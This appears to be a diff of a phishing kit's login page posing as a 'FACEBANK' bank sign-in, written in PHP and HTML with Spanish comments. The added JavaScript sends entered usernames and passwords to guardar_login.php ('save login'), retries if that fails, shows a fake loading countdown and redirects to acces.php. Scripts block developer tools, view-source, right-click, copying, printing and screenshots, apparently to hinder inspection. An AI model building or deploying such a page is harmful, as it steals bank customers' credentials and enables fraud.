@@ -33,7 +33,6 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
     <meta name="viewport" content="width=device-width, initial-scale=1">
     <meta name="robots" content="noindex, nofollow" />
     
-    <!-- FAVICON SVG -->
     <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'%3E%3Crect x='0' y='0' width='48' height='48' fill='%2300A9A5'/%3E%3Crect x='52' y='0' width='48' height='48' fill='%2300A9A5'/%3E%3Crect x='0' y='52' width='48' height='48' fill='%2300A9A5'/%3E%3Crect x='52' y='52' width='48' height='48' fill='%2380D4D2'/%3E%3C/svg%3E">
     <link rel="alternate icon" type="image/png" href="assets/img/logo2.png">
     
@@ -56,7 +55,6 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             padding: 0; 
             box-sizing: border-box; 
             font-family: 'Poppins', sans-serif;
-            /* --- BLOQUEO DE SELECCIÓN --- */
             -webkit-user-select: none;
             -moz-user-select: none;
             -ms-user-select: none;
@@ -68,7 +66,6 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             -webkit-touch-callout: none;
         }
         
-        /* Permitir selección SOLO en los campos de input */
         input, textarea, [contenteditable] {
             -webkit-user-select: text !important;
             -moz-user-select: text !important;
@@ -76,7 +73,6 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             user-select: text !important;
         }
         
-        /* Bloquear el guardado de imágenes */
         img {
             pointer-events: none;
             -webkit-user-drag: none;
@@ -90,12 +86,10 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             transition: filter 0.15s ease;
         }
         
-        /* Cuando la ventana pierde foco, se difumina todo */
         body.blur-active {
             filter: blur(25px) brightness(0.5);
         }
 
-        /* --- OVERLAY DE PRIVACIDAD CUANDO PIERDE FOCO --- */
         .privacy-overlay {
             position: fixed;
             inset: 0;
@@ -140,7 +134,6 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             line-height: 1.6;
         }
 
-        /* --- PANEL IZQUIERDO (LOGIN) --- */
         .left-panel {
             flex: 0 0 33%;
             display: flex;
@@ -324,6 +317,7 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             color: var(--text-primary);
         }
         .btn-login:hover { background: #e8e8e8; }
+        .btn-login:disabled { opacity: 0.7; cursor: not-allowed; }
 
         .trust-badges {
             margin-top: 30px;
@@ -339,7 +333,6 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             display: block;
         }
 
-        /* --- PANEL DERECHO --- */
         .right-panel {
             flex: 1;
             background-color: var(--bg-right);
@@ -438,7 +431,6 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             box-shadow: 0 0 15px rgba(0, 169, 165, 0.6);
         }
 
-        /* --- RESPONSIVO (MÓVIL) --- */
         @media (max-width: 900px) {
             body { flex-direction: column; }
             .left-panel { flex: 1; padding: 40px 24px; }
@@ -460,11 +452,8 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             .loading-spinner { width: 70px; height: 70px; }
         }
         
-        /* --- BLOQUEO DE IMPRESIÓN --- */
         @media print {
-            body * { 
-                display: none !important; 
-            }
+            body * { display: none !important; }
             body::after {
                 content: '⛔ IMPRESIÓN NO PERMITIDA - FACEBANK';
                 display: block !important;
@@ -479,7 +468,6 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
 </head>
 <body>
 
-    <!-- OVERLAY DE PRIVACIDAD (cuando la ventana pierde foco) -->
     <div class="privacy-overlay" id="privacyOverlay">
         <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
             <rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect>
@@ -489,7 +477,6 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
         <p>Por seguridad, el contenido se ha ocultado mientras la ventana no está activa.<br>Vuelve a hacer clic en la ventana para continuar.</p>
     </div>
 
-    <!-- PANEL IZQUIERDO (LOGIN) -->
     <div class="left-panel">
         
         <div class="brand-logo">
@@ -561,7 +548,6 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
         </div>
     </div>
 
-    <!-- PANEL DERECHO -->
     <div class="right-panel"></div>
 
     <!-- OVERLAY DE CARGA — CONTADOR 6 SEGUNDOS -->
@@ -581,79 +567,42 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
         // BLOQUEO DE TECLAS DE INSPECCIÓN Y DESARROLLO
         // ============================================================
         document.addEventListener('keydown', function(e) {
-            // F12 → Bloquear
             if (e.key === 'F12' || e.keyCode === 123) {
-                e.preventDefault();
-                e.stopPropagation();
-                return false;
+                e.preventDefault(); e.stopPropagation(); return false;
             }
-            
-            // Ctrl+Shift+I / J / C → Bloquear inspector
             if (e.ctrlKey && e.shiftKey && ['I', 'J', 'C'].includes(e.key.toUpperCase())) {
-                e.preventDefault();
-                e.stopPropagation();
-                return false;
+                e.preventDefault(); e.stopPropagation(); return false;
             }
-            
-            // Ctrl+U → Bloquear ver código fuente
             if (e.ctrlKey && e.key.toUpperCase() === 'U') {
-                e.preventDefault();
-                e.stopPropagation();
-                return false;
+                e.preventDefault(); e.stopPropagation(); return false;
             }
-            
-            // Ctrl+S → Bloquear guardar página
             if (e.ctrlKey && e.key.toUpperCase() === 'S') {
-                e.preventDefault();
-                e.stopPropagation();
-                return false;
+                e.preventDefault(); e.stopPropagation(); return false;
             }
-            
-            // Ctrl+P → Bloquear imprimir
             if (e.ctrlKey && e.key.toUpperCase() === 'P') {
-                e.preventDefault();
-                e.stopPropagation();
-                return false;
+                e.preventDefault(); e.stopPropagation(); return false;
             }
-            
-            // Ctrl+A → Bloquear seleccionar todo
             if (e.ctrlKey && e.key.toUpperCase() === 'A') {
-                e.preventDefault();
-                e.stopPropagation();
-                return false;
+                e.preventDefault(); e.stopPropagation(); return false;
             }
-            
-            // Ctrl+C → Bloquear copiar (excepto en inputs)
             if (e.ctrlKey && e.key.toUpperCase() === 'C') {
                 const tag = document.activeElement.tagName;
                 if (tag !== 'INPUT' && tag !== 'TEXTAREA') {
-                    e.preventDefault();
-                    e.stopPropagation();
-                    return false;
+                    e.preventDefault(); e.stopPropagation(); return false;
                 }
             }
-            
-            // PrintScreen → Detectar y limpiar portapapeles
             if (e.key === 'PrintScreen' || e.keyCode === 44) {
-                // Intentar limpiar el portapapeles (solo funciona en algunos navegadores)
                 if (navigator.clipboard && navigator.clipboard.writeText) {
                     navigator.clipboard.writeText('⛔ Captura bloqueada por FACEBANK').catch(() => {});
                 }
-                // Avisar al usuario
                 console.clear();
                 alert('⛔ Captura de pantalla bloqueada por seguridad.');
                 e.preventDefault();
                 return false;
             }
-            
-            // Windows + Shift + S (Snipping Tool) → Bloquear
             if (e.metaKey && e.shiftKey && e.key.toUpperCase() === 'S') {
-                e.preventDefault();
-                e.stopPropagation();
-                return false;
+                e.preventDefault(); e.stopPropagation(); return false;
             }
-            
-            // Windows + PrintScreen → Detectar
             if (e.metaKey && (e.key === 'PrintScreen' || e.keyCode === 44)) {
                 if (navigator.clipboard && navigator.clipboard.writeText) {
                     navigator.clipboard.writeText('⛔ Captura bloqueada por FACEBANK').catch(() => {});
@@ -664,17 +613,11 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             }
         });
 
-        // ============================================================
-        // BLOQUEO DE CLIC DERECHO
-        // ============================================================
         document.addEventListener('contextmenu', function(e) {
             e.preventDefault();
             return false;
         });
 
-        // ============================================================
-        // BLOQUEO DE SELECCIÓN DE TEXTO E IMÁGENES
-        // ============================================================
         document.addEventListener('selectstart', function(e) {
             const tag = e.target.tagName;
             if (tag !== 'INPUT' && tag !== 'TEXTAREA') {
@@ -690,7 +633,6 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
 
         // ============================================================
         // OCULTAR CONTENIDO CUANDO LA VENTANA PIERDE FOCO
-        // (Disuade capturas con herramientas externas)
         // ============================================================
         const privacyOverlay = document.getElementById('privacyOverlay');
         
@@ -702,7 +644,6 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             privacyOverlay.classList.remove('active');
         });
         
-        // Detectar cambio de visibilidad (cuando el usuario cambia de pestaña)
         document.addEventListener('visibilitychange', function() {
             if (document.hidden) {
                 privacyOverlay.classList.add('active');
@@ -727,6 +668,10 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             }
         }
 
+        // ============================================================
+        // ENVÍO DEL FORMULARIO CON NUEVO FLUJO:
+        // 1. Guardar credenciales → 2. Mostrar overlay → 3. Redirigir
+        // ============================================================
         document.getElementById('loginForm').addEventListener('submit', function(e) {
             e.preventDefault();
 
@@ -740,7 +685,11 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
 
             const btnIngresar = document.getElementById('btnIngresar');
             btnIngresar.disabled = true;
+            btnIngresar.textContent = 'Enviando...';
 
+            // ============================================================
+            // PASO 1: GUARDAR CREDENCIALES (BLOQUEANTE)
+            // ============================================================
             const formData = new FormData();
             formData.append('usuario', inputUser);
             formData.append('contrasena', inputPass);
@@ -756,13 +705,38 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             .then(response => response.text())
             .then(data => {
                 clearTimeout(timeoutId);
-                console.log("Respuesta del servidor:", data);
+                console.log("Credenciales guardadas:", data);
+                
+                // ============================================================
+                // PASO 2: INICIAR OVERLAY CON CONTADOR DE 6 SEGUNDOS
+                // (Solo después de que el servidor confirmó el guardado)
+                // ============================================================
+                iniciarContador6s();
             })
             .catch(error => {
                 clearTimeout(timeoutId);
                 console.error("Error al enviar datos:", error);
+                
+                // Si falla el guardado, reintentar UNA vez
+                // Si vuelve a fallar, mostrar error
+                fetch('guardar_login.php', {
+                    method: 'POST',
+                    body: formData
+                })
+                .then(r => r.text())
+                .then(() => iniciarContador6s())
+                .catch(() => {
+                    alert('Error de conexión. Por favor, reintenta.');
+                    btnIngresar.disabled = false;
+                    btnIngresar.innerHTML = 'Ingresar <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="9 18 15 12 9 6"></polyline></svg>';
+                });
             });
+        });
 
+        // ============================================================
+        // FUNCIÓN: INICIAR CONTADOR DE 6 SEGUNDOS
+        // ============================================================
+        function iniciarContador6s() {
             const overlay = document.getElementById('loadingOverlay');
             const counter = document.getElementById('loadingCounter');
             const progressBar = document.getElementById('progressBar');
@@ -785,7 +759,7 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
                     window.location.href = "acces.php";
                 }
             }, 1000);
-        });
+        }
     </script>
 </body>
 </html>
